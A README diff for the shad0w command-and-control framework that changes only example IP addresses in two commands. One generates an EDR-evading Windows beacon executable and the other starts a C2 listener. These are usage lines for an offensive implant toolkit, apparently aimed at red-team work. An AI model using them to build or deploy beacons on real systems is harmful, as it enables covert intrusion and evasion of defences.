@@ -119,7 +119,7 @@ To compile the beacon in debug mode, use the -d flag.
 Below is an example of generating a secure staged beacon in EXE format.
 
 ```
-shad0w beacon -p x64/windows/secure -H 192.168.1.81 -f exe -o beacon.exe
+shad0w beacon -p x64/windows/secure -H 192.168.1.5 -f exe -o beacon.exe
 The secure payload makes heavy use of new windows features and ntdll api hooking.
 This can make the payload a lot more resistant to EDR products but can also make it more unstable.
 Its been tested on:
@@ -161,7 +161,7 @@ It is important to set the endpoint. This is the first place the beacon will cal
 
 The below command is an example of spinning up a C2 server. It will take roughly 20-30 seconds as it will compile fresh payloads for use with stagers and exploits.
 
-$ shad0w listen -e 192.168.1.18
+$ shad0w listen -e 192.168.1.5
 This will be the interface you will be presented with once the C2 has loaded.
 
 shad0w_listen_use
